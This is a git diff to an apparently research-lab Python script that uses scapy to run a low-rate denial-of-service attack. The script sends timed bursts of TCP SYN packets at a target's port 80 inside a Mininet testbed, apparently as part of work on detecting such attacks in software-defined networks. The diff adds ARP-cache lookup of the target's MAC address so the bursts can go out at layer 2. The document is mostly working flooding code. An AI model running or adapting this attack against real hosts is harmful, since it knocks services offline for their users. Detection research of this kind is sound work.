@@ -1,8 +1,21 @@
 #mkdir -p ~/Desktop/set3/run_{1..10}
 import os
 from time import sleep, time
-from scapy.all import IP, TCP, send
+from scapy.all import Ether, IP, TCP, send, sendp
 import csv
+
+def get_mac_from_arp(ip):
+    """Reads the system ARP cache to resolve the MAC address of an IP address."""
+    try:
+        with open("/proc/net/arp", "r") as f:
+            lines = f.readlines()[1:]  # Skip header line
+            for line in lines:
+                parts = line.split()
+                if len(parts) >= 4 and parts[0] == ip:
+                    return parts[3]
+    except Exception:
+        pass
+    return None
 
 def ldos_attack(attacker_ips, attacker_interfaces, target_ip, T, t, R, attack_duration, log_file):
     """
@@ -23,6 +36,13 @@ def ldos_attack(attacker_ips, attacker_interfaces, target_ip, T, t, R, attack_du
     packets_per_burst = int(burst_rate * t)     # Total packets in one burst
     sleep_time = T - t                          # Idle time after each burst
 
+    # Resolve target MAC address from local ARP table (Mininet installs static ARP)
+    target_mac = get_mac_from_arp(target_ip)
+    if target_mac:
+        print(f"Resolved target MAC for {target_ip} to: {target_mac}")
+    else:
+        print(f"Warning: Could not resolve target MAC for {target_ip} from ARP cache. Falling back to L3 sending.")
+
     # Record the start time
     attack_start_time = time()
     print(f"Attack started at: {attack_start_time:.7f}")
@@ -38,14 +58,30 @@ def ldos_attack(attacker_ips, attacker_interfaces, target_ip, T, t, R, attack_du
         for attacker_ip, iface in zip(attacker_ips, attacker_interfaces):
             print(f"[{attacker_ip}] Sending burst to {target_ip} via {iface}")
             for _ in range(packets_per_burst):
-                packet = IP(src=attacker_ip, dst=target_ip) / TCP(dport=80, flags='S')
-                try:
-                    send(packet, iface=iface, verbose=False)
-                    total_attack_pkts_sent += 1
-                except OSError as e:
-                    if "Network is unreachable" in str(e):
-                        print(f"Source {attacker_ip} is blocked or not available. Skipping.")
-                        break
+                if target_mac:
+                    packet = Ether(dst=target_mac) / IP(src=attacker_ip, dst=target_ip) / TCP(dport=80, flags='S')
+                    try:
+                        sendp(packet, iface=iface, verbose=False)
+                        total_attack_pkts_sent += 1
+                    except OSError as e:
+                        if "Network is unreachable" in str(e):
+                            print(f"Source {attacker_ip} is blocked or not available. Skipping.")
+                            break
+                        else:
+                            print(f"Error sending packet (sendp): {e}")
+                            sleep(1)
+                else:
+                    packet = IP(src=attacker_ip, dst=target_ip) / TCP(dport=80, flags='S')
+                    try:
+                        send(packet, iface=iface, verbose=False)
+                        total_attack_pkts_sent += 1
+                    except OSError as e:
+                        if "Network is unreachable" in str(e):
+                            print(f"Source {attacker_ip} is blocked or not available. Skipping.")
+                            break
+                        else:
+                            print(f"Error sending packet (send): {e}")
+                            sleep(1)
 
         # Sleep for idle duration
         sleep(sleep_time)
@@ -83,14 +119,14 @@ def log_attack_times(log_file, start_time, end_time, total_packets):
 
 
 # Parameters for Attacker
-attacker_interfaces = ["Attacker-eth0"]  # List of interfaces
+attacker_interfaces = ["h1-eth0"]  # List of interfaces
 attacker_ips = ["10.0.0.1"]                    # List of source IPs
-target_ip = "10.0.0.5"                                    # Target IP
+target_ip = "10.0.0.5"                                    # Target IP (victim h5)
 T = 1                                                      # Total cycle time in seconds
 t = 0.3                                                   # Burst duration in seconds
 R = 75                                                     # Rate during burst in Mbps
 attack_duration =5                                    # Duration of the attack in seconds
-log_file = "/home/anuj/Desktop/tf/logs/venky.csv"          # File to store attack start and end times
+log_file = "/home/anuj/Desktop/ldos-sdn-detection/results/logs/venky.csv"          # File to store attack start and end times
 
 # Execute the attack
 ldos_attack(attacker_ips, attacker_interfaces, target_ip, T, t, R, attack_duration, log_file)
